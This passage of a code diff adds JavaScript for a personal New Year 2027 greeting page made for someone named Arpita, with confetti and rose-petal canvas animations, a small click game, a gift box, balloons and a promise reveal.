+            const colors = ['#ff2e63', '#ffd700', '#00f2ff', '#ff758c', '#ffffff', '#00ff6a'];
+            for (let i = 0; i < count; i++) {
+                particles.push({
+                    x: window.innerWidth / 2,
+                    y: window.innerHeight / 2,
+                    vx: (Math.random() - 0.5) * 16,
+                    vy: (Math.random() - 0.5) * 16 - 4,
+                    size: Math.random() * 8 + 4,
+                    color: colors[Math.floor(Math.random() * colors.length)],
+                    alpha: 1
+                });
+            }
+        }
+        function animateConfetti() {
+            cCtx.clearRect(0, 0, cCanvas.width, cCanvas.height);
+            particles.forEach((p, i) => {
+                p.x += p.vx;
+                p.y += p.vy;
+                p.vy += 0.25;
+                p.alpha -= 0.012;
+                cCtx.globalAlpha = Math.max(0, p.alpha);
+                cCtx.fillStyle = p.color;
+                cCtx.fillRect(p.x, p.y, p.size, p.size);
+                if (p.alpha <= 0) particles.splice(i, 1);
+            });
+            requestAnimationFrame(animateConfetti);
+        }
+        animateConfetti();
+
+        /* --- PAGE 2: Rose Bloom & Blast into photo1.jpg --- */
+        const rCanvas = document.getElementById('roseCanvas');
+        const rCtx = rCanvas.getContext('2d');
+        rCanvas.width = window.innerWidth;
+        rCanvas.height = window.innerHeight;
+        let petals = [];
+        let roseState = 'idle'; // idle, bloom, blast
+
+        function createPetals() {
+            petals = [];
+            for (let i = 0; i < 45; i++) {
+                const angle = (i / 45) * Math.PI * 2;
+                petals.push({
+                    angle,
+                    dist: 0,
+                    targetDist: 50 + (i % 4) * 28,
+                    size: 18 + (i % 3) * 6,
+                    color: i % 2 === 0 ? '#ff0844' : '#ff4b7d',
+                    x: rCanvas.width / 2,
+                    y: rCanvas.height / 2,
+                    vx: 0, vy: 0
+                });
+            }
+        }
+        createPetals();
+
+        function drawRose() {
+            rCtx.clearRect(0, 0, rCanvas.width, rCanvas.height);
+            const cx = rCanvas.width / 2;
+            const cy = rCanvas.height / 2;
+
+            petals.forEach(p => {
+                if (roseState === 'bloom') {
+                    p.dist += (p.targetDist - p.dist) * 0.08;
+                    p.x = cx + Math.cos(p.angle) * p.dist;
+                    p.y = cy + Math.sin(p.angle) * p.dist;
+                } else if (roseState === 'blast') {
+                    p.x += p.vx;
+                    p.y += p.vy;
+                }
+                rCtx.save();
+                rCtx.translate(p.x, p.y);
+                rCtx.rotate(p.angle);
+                rCtx.fillStyle = p.color;
+                rCtx.beginPath();
+                rCtx.ellipse(0, 0, p.size, p.size * 0.65, 0, 0, Math.PI * 2);
+                rCtx.fill();
+                rCtx.restore();
+            });
+            requestAnimationFrame(drawRose);
+        }
+        drawRose();
+
+        function triggerRoseMagic() {
+            const btn = document.getElementById('roseBtn');
+            const p2Text = document.getElementById('p2Text');
+            const photo1 = document.getElementById('photo1Reveal');
+            btn.disabled = true;
+            roseState = 'bloom';
+            p2Text.innerText = "Flower is blooming for you... 🌹";
+
+            setTimeout(() => {
+                roseState = 'blast';
+                petals.forEach(p => {
+                    p.vx = Math.cos(p.angle) * (Math.random() * 14 + 5);
+                    p.vy = Math.sin(p.angle) * (Math.random() * 14 + 5);
+                });
+                launchConfetti(100);
+                p2Text.innerText = "And the petals formed the prettiest picture! 💖";
+                setTimeout(() => {
+                    photo1.classList.add('show');
+                }, 400);
+            }, 1800);
+        }
+
+        /* --- PAGE 4: Game --- */
+        let score = 0;
+        let gameInterval;
+        function startGame() {
+            score = 0;
+            document.getElementById('score').innerText = score;
+            document.getElementById('gameWinMsg').innerText = "";
+            document.getElementById('startGameBtn').disabled = true;
+            const area = document.getElementById('gameArea');
+            area.innerHTML = "";
+            const icons = ['💖', '🌟', '🎉', '💝', '✨'];
+
+            gameInterval = setInterval(() => {
+                const el = document.createElement('div');
+                el.className = 'falling-item';
+                el.innerText = icons[Math.floor(Math.random() * icons.length)];
+                el.style.left = Math.random() * (area.clientWidth - 40) + 'px';
+                el.style.top = '-40px';
+                area.appendChild(el);
+
+                let topPos = -40;
+                const fall = setInterval(() => {
+                    topPos += 3.5;
+                    el.style.top = topPos + 'px';
+                    if (topPos > area.clientHeight) {
+                        clearInterval(fall);
+                        el.remove();
+                    }
+                }, 20);
+
+                el.onclick = () => {
+                    score++;
+                    document.getElementById('score').innerText = score;
+                    el.remove();
+                    clearInterval(fall);
+                    if (score >= 10) {
+                        clearInterval(gameInterval);
+                        document.getElementById('gameWinMsg').innerText = "Yay! You won my heart again, Arpita! 🎉💖";
+                        document.getElementById('startGameBtn').disabled = false;
+                        launchConfetti(120);
+                    }
+                };
+            }, 700);
+        }
+
+        /* --- PAGE 5: Gift Box --- */
+        function openGift() {
+            const box = document.getElementById('giftBox');
+            if (!box.classList.contains('open')) {
+                box.classList.add('open');
+                document.getElementById('penguinMsg').innerText = "Cute Penguin says: Happy New Year 2027 Arpita! 🐧❤️";
+                launchConfetti(80);
+            }
+        }
+
+        /* --- PAGE 6: Balloons --- */
+        function flyAndBlastBalloons() {
+            const bunch = document.getElementById('balloonBunch');
+            bunch.classList.add('fly');
+            document.getElementById('p6Title').innerText = "Up, up & away... 🎈";
+            setTimeout(() => {
+                bunch.style.display = 'none';
+                launchConfetti(180);
+                setTimeout(() => launchConfetti(150), 350);
+                document.getElementById('p6Title').style.display = 'none';
+                document.getElementById('ny2027Msg').style.display = 'block';
+            }, 1300);
+        }
+
+        /* --- PAGE 7: Promise --- */
+        function makePromise() {
+            document.getElementById('promiseBtn').style.display = 'none';
+            document.getElementById('promiseReply').style.display = 'block';
+            launchConfetti(200);
+            setTimeout(() => launchConfetti(150), 400);
+        }
     </script>
 </body>
 </html>
